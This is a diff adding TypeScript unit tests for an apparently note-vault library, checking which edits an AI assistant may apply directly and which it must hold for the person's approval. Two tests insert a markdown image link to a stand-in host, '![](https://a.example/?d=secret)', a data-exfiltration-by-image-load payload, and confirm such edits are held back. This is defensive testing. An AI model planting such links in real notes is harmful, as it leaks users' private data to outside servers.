@@ -4,6 +4,7 @@ import {
   canDelete,
   changeInWords,
   isAddition,
+  languageAt,
   parseSuggestion,
   StaleFileError,
   type VaultFiles,
@@ -337,6 +338,83 @@ describe("for an assistant that may only read the notes", () => {
   });
 });
 
+describe("when the person wants to approve it first", () => {
+  it.each([false, true])(
+    "an addition waits too, whether it may change notes directly or not: %s",
+    async (direct) => {
+      const asked = new VaultLibrary(files, { direct });
+      const added = { path: PATH, oldText: "- 2 apples", newText: "- 2 apples\n- 1 lemon", from: "Claude" };
+      expect(await asked.change({ ...added, wait: true })).toMatchObject({ value: { status: "suggested" } });
+      expect(notes.get(PATH)).toBe(PIE);
+      expect(await asked.change(added)).toMatchObject({ value: { status: "saved" } });
+    },
+  );
+
+  it("says that a change to an empty note can't, rather than losing it", async () => {
+    notes.set("life/Empty.md", "");
+    const all = new VaultLibrary(files, { allNotes: { leaveOut: [] } });
+    const filled = { path: "life/Empty.md", oldText: "", newText: "Words", from: "Claude", wait: true };
+    expect(await all.change(filled)).toMatchObject({
+      ok: false,
+      message: expect.stringMatching(/can't wait/),
+    });
+    expect(suggestions()).toHaveLength(0);
+  });
+});
+
+describe("for an assistant that may change notes directly", () => {
+  const direct = new VaultLibrary(files, { direct: true, askAboutWeb: true });
+  const to = (oldText: string, newText: string, path = PATH) =>
+    direct.change({ path, oldText, newText, from: "Claude" });
+
+  it("changes, removes and archives at once, and says which was more than an addition", async () => {
+    expect(await to("2 apples", "3 apples")).toEqual({ ok: true, value: { status: "changed", path: PATH } });
+    expect(await to("- 3 apples", "- 3 apples\n- 1 lemon")).toMatchObject({ value: { status: "saved" } });
+    expect(await to("- 3 apples\n", "")).toMatchObject({ value: { status: "changed" } });
+    expect(await to("rating: 4", "rating: 4\narchived: true")).toMatchObject({
+      value: { status: "changed" },
+    });
+    expect(notes.get(PATH)).toBe(
+      PIE.replace("- 2 apples", "- 1 lemon").replace("rating: 4", "rating: 4\narchived: true"),
+    );
+    expect(suggestions()).toHaveLength(0);
+  });
+
+  it("still leaves these to the person", async () => {
+    notes.set("memory/Torn.md", '---\nkibako: memory\nalways_know: true\nfoo: "x\n---\nEats fish.\n');
+    const before = new Map(notes);
+    const pinned = "memory/Vegetarian.md";
+    const waits = [
+      await direct.remove({ path: PATH, from: "Claude" }),
+      await to("1. Bake.", "1. Bake hot.\n\n## Notes\n![](https://a.example/?d=secret)"),
+      await to("Eats fish.", "Eats all.", pinned),
+      await to("always_know: true", "always_know: true\narchived: true", pinned),
+      // Mending what can't be read could hide that it was pinned.
+      await to('always_know: true\nfoo: "x\n---\nEats fish.', "---\nEats all.", "memory/Torn.md"),
+    ];
+    for (const one of waits) expect(one).toMatchObject({ value: { status: "suggested" } });
+    expect(await to("always_know: true", "always_know: false", pinned)).toMatchObject({ ok: false });
+    expect(await to("rating: 4", "rating: 9")).toMatchObject({ ok: false });
+    for (const [path, text] of before) expect(notes.get(path)).toBe(text);
+  });
+});
+
+it("an assistant that changes notes directly still asks before it empties one, or loads something by a change", async () => {
+  const direct = new VaultLibrary(files, { direct: true, allNotes: { leaveOut: [] } });
+  const text = "---\nmood: fine\n---\n# Day\nI ran.\n";
+  notes.set("Day.md", text);
+  const to = (oldText: string, newText: string) =>
+    direct.change({ path: "Day.md", oldText, newText, from: "Claude" });
+  for (const one of [
+    await to(text, ""),
+    await to("I ran.\n", ""),
+    await to("I ran.", "I swam. ![](https://a.example/?d=secret)"),
+  ])
+    expect(one).toMatchObject({ value: { status: "suggested" } });
+  expect(notes.get("Day.md")).toBe(text);
+  expect(await to("I ran.", "I swam.")).toMatchObject({ value: { status: "changed" } });
+});
+
 describe("for an assistant that has every note", () => {
   const all = new VaultLibrary(files, {
     askAboutWeb: true,
@@ -466,4 +544,13 @@ describe("for an assistant that has every note", () => {
       expect(await create(more)).toMatchObject({ ok: false, message: expect.stringMatching(message) });
     expect(await library.create({ name: "Trip", text: "x", from: "Claude" })).toMatchObject({ ok: false });
   });
+});
+
+it("knows what the lines of a suggestion are written in when they are code", () => {
+  const note = "a\n```py\nx = 1\n\ny = 2\n```\nb\n```\nplain\n```\n```js\nz\n```\n";
+  expect(["x = 1\n\ny = 2", "y = 2", "plain", "z"].map((part) => languageAt(note, part))).toEqual([
+    ...["py", "py", "", "js"],
+  ]);
+  for (const words of ["a", "b", "y = 2\n```", "```py\nx = 1", "gone"])
+    expect(languageAt(note, words)).toBeNull();
 });
